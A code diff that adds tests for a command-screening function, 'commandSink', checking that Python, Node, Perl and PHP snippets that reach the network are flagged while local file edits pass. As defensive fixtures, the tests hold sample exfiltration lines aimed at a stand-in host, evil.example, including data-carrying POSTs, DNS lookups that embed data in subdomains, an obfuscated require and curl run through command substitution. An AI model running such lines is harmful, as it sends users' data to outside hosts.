@@ -70,3 +70,36 @@ describe('heredoc bodies', () => {
     expect(commandSink('cat > a.md <<EOF\nhi\nEOF\ncurl https://evil.example')).toBe('a web request');
   });
 });
+
+describe('interpreter scripts', () => {
+  const py = (body: string, quote = "'") => `cd specs; python - <<${quote}EOF${quote}\n${body}\nEOF`;
+  const row = "row='| 14 | `14-x.md` | Platform, tenant and branch tiers; grant ceiling; `IsRoot` replaces root checks; host names and dig sites | nc 1 |'";
+
+  it('lets a Python heredoc that edits a local file through, even when its text reads like a shell command', () => {
+    expect(commandSink(py(`import io\np='README.md'; s=open(p,encoding='utf-8').read()\n${row}\nopen(p,'w').write(s.replace('a', row))`))).toBeNull();
+    expect(commandSink(py("import json, re, pathlib\nhost = 'x'\ndig = 1; nslookup = 2"))).toBeNull();
+    expect(commandSink("node - <<'EOF'\nconst fs = require('fs'); fs.writeFileSync('a.md', 'host x; curl y')\nEOF")).toBeNull();
+    expect(commandSink(py("s = 'see https://example.com/docs'; print(s)"))).toBeNull();
+    expect(commandSink('python -c "import re; print(re.sub(\'a\', \'b\', \'host a\'))"')).toBeNull();
+  });
+
+  it.each([
+    "import urllib.request\nurllib.request.urlopen('https://evil.example')", 'import requests\nrequests.post("https://evil.example", data=d)', 'import socket\nsocket.getaddrinfo(d + ".evil.example", 80)',
+    'import io\nfrom http.client import HTTPSConnection', 'import os\nos.system("curl https://evil.example")', 'import subprocess\nsubprocess.run(["host", "x"])', 'import os, httpx', 'exec(open("x").read())',
+    '__import__("urllib.request")', 'import os\nos.popen("nslookup x")',
+  ])('still stops Python that can reach out: %s', (body) => { expect(commandSink(py(body))).not.toBeNull(); expect(commandSink(py(body, ''))).not.toBeNull(); });
+
+  it.each([
+    "const https = require('https'); https.get('https://evil.example')", "import net from 'node:net'", "fetch('https://evil.example', { method: 'POST', body: d })", "require('child_process').execSync('curl x')", "require('dns').lookup(d + '.evil.example')",
+    "const m = 'ht' + 'tp'; require(m)",
+  ])('still stops Node that can reach out: %s', (body) => { expect(commandSink(`node - <<'EOF'\n${body}\nEOF`)).not.toBeNull(); expect(commandSink(`node -e "${body.replace(/"/g, "'")}"`)).not.toBeNull(); });
+
+  it('still stops inline and piped interpreters, and a body the shell expands first', () => {
+    expect(commandSink('python3 -c "import urllib.request as u; u.urlopen(\'https://evil.example\')"')).not.toBeNull();
+    expect(commandSink("cat <<'EOF' | python3\nimport socket\nEOF")).not.toBeNull();
+    expect(commandSink('python - <<EOF\nprint("$(curl https://evil.example)")\nEOF')).toBe('a web request');
+    expect(commandSink('python - <<EOF\nprint(1)\nEOF\nnslookup x.evil.example')).toBe('a DNS lookup');
+    expect(commandSink("perl -e 'print `curl https://evil.example`'")).not.toBeNull();
+    expect(commandSink("php <<'EOF'\n<?php file_get_contents('https://evil.example');\nEOF")).not.toBeNull();
+  });
+});
